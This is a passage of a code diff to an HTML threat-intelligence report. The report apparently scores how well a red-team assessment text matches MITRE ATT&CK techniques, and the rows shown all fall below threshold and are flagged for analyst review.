               <td><span class="pill review">T1048.002</span></td>
               <td>Exfiltration Over Asymmetric Encrypted Non-C2 Protocol</td>
               <td>Exfiltration</td>
-              <td>0.154</td>
-              <td class="snippet">Below threshold (combined=0.15 &lt; 0.35; BM25=0.30, cos=0.09) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1559.001 component object model execution below threshold (combined=0.15 &lt; 0.35; bm25=0.30, cos=0.09) — flagged for analyst review.">
-              <td><span class="pill review">T1559.001</span></td>
-              <td>Component Object Model</td>
-              <td>Execution</td>
               <td>0.154</td>
               <td class="snippet">Below threshold (combined=0.15 &lt; 0.35; BM25=0.30, cos=0.09) — flagged for analyst review.</td>
             </tr>
@@ -2469,12 +2460,12 @@ A Tale of Two SOCs: Insights From Two Red Team Assessments
               <td class="snippet">Below threshold (combined=0.15 &lt; 0.35; BM25=0.24, cos=0.12) — flagged for analyst review.</td>
             </tr>
             
-            <tr class="review-row capped-row hidden-row" data-search="t1686.001 cloud firewall defense impairment below threshold (combined=0.15 &lt; 0.35; bm25=0.40, cos=0.05) — flagged for analyst review.">
-              <td><span class="pill review">T1686.001</span></td>
-              <td>Cloud Firewall</td>
-              <td>Defense Impairment</td>
+            <tr class="review-row capped-row hidden-row" data-search="t1496.003 sms pumping impact below threshold (combined=0.15 &lt; 0.35; bm25=0.28, cos=0.10) — flagged for analyst review.">
+              <td><span class="pill review">T1496.003</span></td>
+              <td>SMS Pumping</td>
+              <td>Impact</td>
               <td>0.153</td>
-              <td class="snippet">Below threshold (combined=0.15 &lt; 0.35; BM25=0.40, cos=0.05) — flagged for analyst review.</td>
+              <td class="snippet">Below threshold (combined=0.15 &lt; 0.35; BM25=0.28, cos=0.10) — flagged for analyst review.</td>
             </tr>
             
             <tr class="review-row capped-row hidden-row" data-search="t1127.002 clickonce stealth, execution below threshold (combined=0.15 &lt; 0.35; bm25=0.24, cos=0.11) — flagged for analyst review.">
@@ -2485,12 +2476,12 @@ A Tale of Two SOCs: Insights From Two Red Team Assessments
               <td class="snippet">Below threshold (combined=0.15 &lt; 0.35; BM25=0.24, cos=0.11) — flagged for analyst review.</td>
             </tr>
             
-            <tr class="review-row capped-row hidden-row" data-search="t1547.001 registry run keys / startup folder persistence, privilege escalation below threshold (combined=0.15 &lt; 0.35; bm25=0.31, cos=0.08) — flagged for analyst review.">
-              <td><span class="pill review">T1547.001</span></td>
-              <td>Registry Run Keys / Startup Folder</td>
-              <td>Persistence, Privilege Escalation</td>
+            <tr class="review-row capped-row hidden-row" data-search="t1049 system network connections discovery discovery below threshold (combined=0.15 &lt; 0.35; bm25=0.16, cos=0.15) — flagged for analyst review.">
+              <td><span class="pill review">T1049</span></td>
+              <td>System Network Connections Discovery</td>
+              <td>Discovery</td>
               <td>0.152</td>
-              <td class="snippet">Below threshold (combined=0.15 &lt; 0.35; BM25=0.31, cos=0.08) — flagged for analyst review.</td>
+              <td class="snippet">Below threshold (combined=0.15 &lt; 0.35; BM25=0.16, cos=0.15) — flagged for analyst review.</td>
             </tr>
             
             <tr class="review-row capped-row hidden-row" data-search="t1114.001 local email collection collection below threshold (combined=0.15 &lt; 0.35; bm25=0.18, cos=0.14) — flagged for analyst review.">
@@ -2509,12 +2500,12 @@ A Tale of Two SOCs: Insights From Two Red Team Assessments
               <td class="snippet">Below threshold (combined=0.15 &lt; 0.35; BM25=0.25, cos=0.11) — flagged for analyst review.</td>
             </tr>
             
-            <tr class="review-row capped-row hidden-row" data-search="t1556.001 domain controller authentication defense impairment, persistence, credential access below threshold (combined=0.15 &lt; 0.35; bm25=0.13, cos=0.16) — flagged for analyst review.">
-              <td><span class="pill review">T1556.001</span></td>
-              <td>Domain Controller Authentication</td>
-              <td>Defense Impairment, Persistence, Credential Access</td>
+            <tr class="review-row capped-row hidden-row" data-search="t1027 obfuscated files or information stealth below threshold (combined=0.15 &lt; 0.35; bm25=0.25, cos=0.11) — flagged for analyst review.">
+              <td><span class="pill review">T1027</span></td>
+              <td>Obfuscated Files or Information</td>
+              <td>Stealth</td>
               <td>0.151</td>
-              <td class="snippet">Below threshold (combined=0.15 &lt; 0.35; BM25=0.13, cos=0.16) — flagged for analyst review.</td>
+              <td class="snippet">Below threshold (combined=0.15 &lt; 0.35; BM25=0.25, cos=0.11) — flagged for analyst review.</td>
             </tr>
             
             <tr class="review-row capped-row hidden-row" data-search="t1596.003 digital certificates reconnaissance below threshold (combined=0.15 &lt; 0.35; bm25=0.26, cos=0.10) — flagged for analyst review.">
